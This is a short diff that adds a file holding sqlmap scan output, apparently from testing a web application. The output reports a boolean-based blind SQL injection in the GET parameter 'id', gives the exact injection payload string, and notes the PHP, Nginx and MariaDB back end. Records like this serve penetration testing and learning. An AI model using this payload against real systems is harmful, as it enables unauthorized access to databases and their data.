@@ -1,0 +1,9 @@
+sqlmap identified the following injection point(s) with a total of 40 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: id=1' AND 8321=8321 AND 'xioL'='xioL&Submit=Submit
+---
+web application technology: PHP 8.5.12, Nginx 1.31.6
+back-end DBMS: MySQL >= 5.0.0 (MariaDB fork)
